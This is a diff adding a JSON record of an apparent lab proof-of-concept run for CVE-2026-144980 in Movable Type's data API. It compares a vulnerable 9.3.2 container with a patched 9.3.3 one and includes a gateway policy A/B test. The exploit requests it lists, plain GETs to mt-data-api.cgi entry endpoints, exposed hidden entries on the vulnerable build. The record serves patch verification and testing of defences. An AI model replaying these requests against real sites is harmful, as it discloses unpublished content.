@@ -1,0 +1,97 @@
+{
+  "arms": {
+    "patched": {
+      "container": "ff-mt-144980-patched",
+      "exploit_bytes": 749,
+      "exploit_evidence": [
+        {
+          "body_sha256": "b239e6b220de5128b10896be399bc27ffa72fac9764fae90578000aeef980fa8",
+          "bytes": 749,
+          "classification": "mt-list(1 of 1)",
+          "request": "GET /mt/mt-data-api.cgi/v2/entries?blog_id=1",
+          "status": 200
+        },
+        {
+          "body_sha256": "488168e478da4a52372cc742c076bc629ac3e161c336d8ba07cd5c1419fa31dc",
+          "bytes": 100,
+          "classification": "mt-withheld(GET /v2/entries/42)",
+          "request": "GET /mt/mt-data-api.cgi/v2/entries/42",
+          "status": 404
+        },
+        {
+          "body_sha256": "de60281ed1392a5548d5eee045f65415aad77f315b5cbc774c745dd3e18b472e",
+          "bytes": 779,
+          "classification": "mt-list(1 of 1)",
+          "request": "GET /mt/mt-data-api.cgi?__mode=list&blog_id=1&type=entry",
+          "status": 200
+        }
+      ],
+      "exploit_request": "GET /mt/mt-data-api.cgi/v2/entries?blog_id=1",
+      "exploit_sha256": "b239e6b220de5128b10896be399bc27ffa72fac9764fae90578000aeef980fa8",
+      "exploit_status": 200,
+      "image": "localhost/ff-mt-144980:9.3.3-patched",
+      "matched": 75,
+      "port": "8187",
+      "rows": 75,
+      "target": "http://10.20.0.226:8187",
+      "verdict": "NOT-VULNERABLE",
+      "version": "9.3.3"
+    },
+    "vuln": {
+      "container": "ff-mt-144980-vuln",
+      "exploit_bytes": 2338,
+      "exploit_evidence": [
+        {
+          "body_sha256": "ccf9de0d1241610cb8e1b6dc927a81cf3062424d040adcd630313e047d95e366",
+          "bytes": 2338,
+          "classification": "mt-list(4 of 4, hidden=entry:42,entry:43,entry:46)",
+          "request": "GET /mt/mt-data-api.cgi/v2/entries?blog_id=1",
+          "status": 200
+        },
+        {
+          "body_sha256": "71d9008db442ab5775275345b2710c245f78429a35a223676a49e6a941d7604f",
+          "bytes": 629,
+          "classification": "mt-disclosed(entry:42)",
+          "request": "GET /mt/mt-data-api.cgi/v2/entries/42",
+          "status": 200
+        },
+        {
+          "body_sha256": "614875a97441a42ffd5c296c46a1ba6b745b918478bcdd76b0556fedf2e7787b",
+          "bytes": 2368,
+          "classification": "mt-list(4 of 4, hidden=entry:42,entry:43,entry:46)",
+          "request": "GET /mt/mt-data-api.cgi?__mode=list&blog_id=1&type=entry",
+          "status": 200
+        }
+      ],
+      "exploit_request": "GET /mt/mt-data-api.cgi/v2/entries?blog_id=1",
+      "exploit_sha256": "ccf9de0d1241610cb8e1b6dc927a81cf3062424d040adcd630313e047d95e366",
+      "exploit_status": 200,
+      "image": "localhost/ff-mt-144980:9.3.2-vuln",
+      "matched": 75,
+      "port": "8186",
+      "rows": 75,
+      "target": "http://10.20.0.226:8186",
+      "verdict": "EXPLOITED",
+      "version": "9.3.2"
+    }
+  },
+  "cve": "CVE-2026-144980",
+  "entry_sha256": "",
+  "gateway_ab": {
+    "backend": "http://10.20.0.226:8186",
+    "claims_with": 65,
+    "claims_without": 0,
+    "generated_by": "lab/mt-144980/gw-ab.py",
+    "inline_with": 65,
+    "inline_without": 0,
+    "port_with": 8897,
+    "port_without": 8898,
+    "probes": 75,
+    "with_policy_sha256": "1cec09514e6b1dc1ceedceb3f8ba50b9365d6ada1e32be470c434ec51d7da4b0",
+    "without_policy_sha256": "e882ec8838e1e88e081630ef8f003c8cdb3bfbb1d6a5b7873aeb3300b5b841b3"
+  },
+  "measured_at": "2026-12-24T00:27:35Z",
+  "run": "data/lab/poc-runs/CVE-2026-144980-20261224T002724Z",
+  "stamp": "20261224T002724Z",
+  "store_sha256": "5d3ca633c40410605b1e4f06b9c55170049b383ff62be69a283992fb6a767bed"
+}
